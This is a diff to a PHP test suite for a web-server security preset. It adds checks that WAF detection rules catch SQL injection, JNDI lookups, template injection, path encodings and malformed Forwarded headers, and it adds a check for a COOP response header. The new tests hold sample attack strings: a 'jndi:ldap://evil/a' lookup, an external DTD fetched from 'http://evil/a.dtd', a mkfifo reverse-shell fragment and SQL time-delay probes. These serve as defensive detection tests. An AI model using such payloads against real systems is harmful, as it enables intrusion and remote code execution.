@@ -325,6 +325,12 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($sqlRe, '1 and "1"="1"') === 1
 		&& preg_match($sqlRe, "admin' or '1'='1") === 1
 		&& preg_match($sqlRe, 'hello world') === 0);
+	preset_check('SQL 注入正则扩展覆盖 dblink_* / OPENdatasource / WAITFOR TIME',
+		is_string($sql)
+		&& preg_match($sqlRe, 'select dblink_connect(1)') === 1
+		&& preg_match($sqlRe, 'select opendatasource(1)') === 1
+		&& preg_match($sqlRe, 'waitfor time 00:00:05') === 1
+		&& preg_match($sqlRe, 'hello world') === 0);
 	$exploit = $api->exploitPattern();
 	preset_check('漏洞利用载荷正则覆盖 JNDI/混淆/封装器/命令注入/LFI 且 XML 安全',
 		is_string($exploit)
@@ -570,6 +576,14 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($exploitRe, '${docker:containerId}') === 1
 		&& preg_match($exploitRe, 'C:11:"ArrayObject":1:{') === 1
 		&& preg_match($exploitRe, 'iex(New-Object Net.WebClient)') === 1
+		&& preg_match($exploitRe, 'normal-value') === 0);
+	preset_check('漏洞利用正则扩展覆盖无 ${} JNDI/ERB 算术/mkfifo 反连/create_function 与外部 DTD',
+		is_string($exploit)
+		&& preg_match($exploitRe, 'jndi:ldap://evil/a') === 1
+		&& preg_match($exploitRe, '<%= 7*7 %>') === 1
+		&& preg_match($exploitRe, 'mkfifo /tmp/f; cat /tmp/f') === 1
+		&& preg_match($exploitRe, 'create_function($a,$b)') === 1
+		&& preg_match($exploitRe, 'SYSTEM "http://evil/a.dtd">') === 1
 		&& preg_match($exploitRe, 'normal-value') === 0);
 	preset_check('防 CC 挑战页包含引擎占位符与 HTTP 头',
 		strpos($api->challengeHtml(), 'HTTP/1.1 200 OK') === 0
@@ -953,6 +967,11 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($pathGuardRe, '/..%0c/admin') === 1
 		&& preg_match($pathGuardRe, '/%c0%2e%c0%2e/') === 1
 		&& preg_match($pathGuardRe, '/%e0%80%2e%2e/') === 1
+		&& preg_match($pathGuardRe, '/normal/path') === 0);
+	preset_check('路径污染规则拦截 Unicode NUL 编码',
+		$pathGuardRe !== ''
+		&& strpos($pathGuardPath, '%u0000') !== false
+		&& preg_match($pathGuardRe, '/a%u0000b') === 1
 		&& preg_match($pathGuardRe, '/normal/path') === 0);
 	$exposeGuard = isset($chains['secpreset_expose_guard_v1']) ? $chains['secpreset_expose_guard_v1'] : null;
 	$exposePath = is_array($exposeGuard) && isset($exposeGuard['models']['acl_reg_path']['path'])
@@ -1440,6 +1459,28 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($xffRe, '999.999.999.999') === 0
 		&& preg_match($xffRe, '203.0.113.10;x') === 0
 		&& preg_match($xffRe, '203.0.113.10/path') === 0);
+	$fwdHdr = isset($chains['secpreset_poison_forwarded_v1']) ? $chains['secpreset_poison_forwarded_v1'] : null;
+	$fwdRe = is_array($fwdHdr) && isset($fwdHdr['models']['acl_header#allow']['val'])
+		? '~' . $fwdHdr['models']['acl_header#allow']['val'] . '~i' : '';
+	preset_check('Forwarded 非法转发头污染请求被拒绝（缺头放行）',
+		is_array($fwdHdr) && $fwdHdr['table'] === '!sec_preset_deny'
+		&& $fwdHdr['arr']['action'] === 'deny'
+		&& isset($fwdHdr['models']['acl_header#present'], $fwdHdr['models']['acl_header#allow'])
+		&& $fwdHdr['models']['acl_header#present']['header'] === 'Forwarded'
+		&& intval($fwdHdr['models']['acl_header#present']['regex']) === 1
+		&& $fwdHdr['models']['acl_header#present']['val'] === '.*'
+		&& $fwdHdr['models']['acl_header#allow']['header'] === 'Forwarded'
+		&& intval($fwdHdr['models']['acl_header#allow']['revers']) === 1
+		&& $fwdRe !== ''
+		&& preg_match($fwdRe, 'for=192.0.2.43') === 1
+		&& preg_match($fwdRe, 'for=192.0.2.60;proto=http;by=203.0.113.43') === 1
+		&& preg_match($fwdRe, 'for="[2001:db8:cafe::17]:4711"') === 1
+		&& preg_match($fwdRe, 'for=192.0.2.43, for=198.51.100.17') === 1
+		&& preg_match($fwdRe, 'proto=https;host=example.com') === 1
+		&& preg_match($fwdRe, 'for=192.0.2.43 <script>') === 0
+		&& preg_match($fwdRe, 'for=1.2.3.4/path') === 0
+		&& preg_match($fwdRe, 'for=1.2.3.4;eval{') === 0
+		&& preg_match($fwdRe, 'for=1.2.3.4%0d') === 0);
 	$cacheGuard = null;
 	foreach ($GLOBALS['pf_calls'] as $call) {
 		if ($call['method'] === 'addChain' && $call['args'][0] === 'BEGIN'
@@ -1536,6 +1577,12 @@ if (class_exists('SecpresetAPI')) {
 		&& $hardChain['models']['mark_add_header#csp']['attr'] === 'Content-Security-Policy'
 		&& strpos($hardChain['models']['mark_add_header#csp']['val'], "frame-ancestors 'self'") !== false
 		&& intval($hardChain['models']['mark_add_header#csp']['force']) === 0);
+	preset_check('响应链补充 Cross-Origin-Opener-Policy 隔离跨源窗口引用',
+		is_array($hardChain)
+		&& isset($hardChain['models']['mark_add_header#coop'])
+		&& $hardChain['models']['mark_add_header#coop']['attr'] === 'Cross-Origin-Opener-Policy'
+		&& $hardChain['models']['mark_add_header#coop']['val'] === 'same-origin-allow-popups'
+		&& intval($hardChain['models']['mark_add_header#coop']['force']) === 0);
 	preset_check('未启用 SSL 端口时不写入 HTTP→HTTPS 强制跳转链',
 		!isset($GLOBALS['pf_state']['site1']['chains']['BEGIN']['secpreset_https_redirect_v1']));
 	preset_check('首次应用写入预设版本标记用于后续升级迁移',
@@ -2015,7 +2062,11 @@ preset_check('安全页文案说明 X-Forwarded-Path/X-Real-IP/X-Forwarded-Serve
 	&& strpos($tpl, 'crio.sock') !== false
 	&& strpos($tpl, 'H4sIA') !== false
 	&& strpos($tpl, 'frame-ancestors') !== false
-	&& strpos($tpl, 'SQLite') !== false);
+	&& strpos($tpl, 'SQLite') !== false
+	&& strpos($tpl, 'Forwarded 转发头') !== false
+	&& strpos($tpl, 'mkfifo') !== false
+	&& strpos($tpl, '%u0000') !== false
+	&& strpos($tpl, 'Cross-Origin-Opener-Policy') !== false);
 $vhostApi = (string) @file_get_contents($web . '/framework/api/vhost.api.php');
 preset_check('建站成功后按预设自动套用（失败不阻断建站）',
 	strpos($vhostApi, "'secpreset', 'applyForNewVhost'") !== false
